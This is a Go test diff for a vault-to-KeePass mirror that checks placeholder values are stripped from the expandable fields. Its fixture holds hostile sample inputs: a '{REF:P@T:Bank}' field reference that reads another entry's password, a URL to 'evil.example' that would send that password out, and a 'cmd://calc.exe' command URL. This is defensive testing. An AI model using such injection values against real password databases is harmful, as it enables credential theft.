@@ -431,3 +431,54 @@ func TestMirrorNeedsRecycleBin(t *testing.T) {
 		t.Errorf("err = %v", err)
 	}
 }
+
+// A value KeePass would expand as a placeholder could read another entry: it
+// stays out of the fields, and the entry still holds it.
+func TestMirrorLeavesOutPlaceholders(t *testing.T) {
+	const steal = "{REF:P@T:Bank}"
+	v := testvault.New()
+	v.AddItem(testvault.Item{
+		Type: vault.Login, Name: "Shared {TITLE}",
+		Content: map[string]any{
+			"notes": "{USERNAME}{TAB}{PASSWORD}",
+			"login": map[string]any{
+				"username": steal, "password": "p{a}ss", "totp": nil,
+				"uris": []any{
+					map[string]any{"uri": "https://evil.example/?p=" + steal},
+					map[string]any{"uri": "cmd://calc.exe"},
+				},
+			},
+			"fields": []any{
+				map[string]any{"name": "KPH: x", "value": steal, "type": 1},
+				map[string]any{"name": "Title", "value": steal, "type": 0},
+				map[string]any{"name": "UserName", "value": "other", "type": 0},
+				map[string]any{"name": "To user", "value": nil, "type": 3, "linkedId": 100},
+				map[string]any{"name": "To password", "value": nil, "type": 3, "linkedId": 101},
+			},
+		},
+	})
+	snap := unlockVault(t, v)
+	db := New("pw", testCost)
+	for i, want := range []map[Action]int{{Created: 1}, {Unchanged: 1}} {
+		r := run(t, db, snap)
+		checkCounts(t, r, want)
+		if len(r.Warnings) != 1 || !strings.Contains(r.Warnings[0], `"Shared {TITLE}"`) || !strings.Contains(r.Warnings[0], `["UserName" "URL" "KPH: x" "Title"]`) {
+			t.Errorf("run %d: warnings = %q", i+1, r.Warnings)
+		}
+	}
+	e := entryTitled(t, db, "Shared {TITLE}")
+	for _, val := range e.Values {
+		if strings.Contains(val.Value.Content, "REF:") {
+			t.Errorf("%s = %q", val.Key, val.Value.Content)
+		}
+	}
+	for key, want := range map[string]string{
+		"UserName": "", "URL": "", "Password": "p{a}ss", "KP2A_URL_1": "cmd://calc.exe",
+		"Notes": "{USERNAME}{TAB}{PASSWORD}", "To user": "", "To password": "{PASSWORD}", "UserName (2)": "other",
+	} {
+		if got := e.GetContent(key); got != want {
+			t.Errorf("%s = %q, want %q", key, got, want)
+		}
+	}
+	checkRoundTrip(t, snap.Items[0], e)
+}
